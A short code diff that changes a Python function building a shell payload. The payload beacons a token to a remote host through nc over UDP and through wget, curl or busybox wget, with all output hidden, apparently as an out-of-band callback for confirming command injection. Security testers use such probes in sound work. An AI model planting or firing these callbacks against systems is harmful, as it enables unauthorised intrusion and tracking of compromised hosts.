@@ -20,7 +20,7 @@ def udp(token, host, port=52777):
 def payload(token, host):
     url = f"http://{host}/k/{token}"
     return (
-        f"nc -u -w1 {host} 52777 </dev/null >/dev/null 2>&1; "
+        f"printf 'V4 {token}\\n' | nc -u -w1 {host} 52777 >/dev/null 2>&1; "
         f"wget -qO- '{url}' >/dev/null 2>&1 || "
         f"curl -s -m 6 '{url}' >/dev/null 2>&1 || "
         f"busybox wget -qO- '{url}' >/dev/null 2>&1"
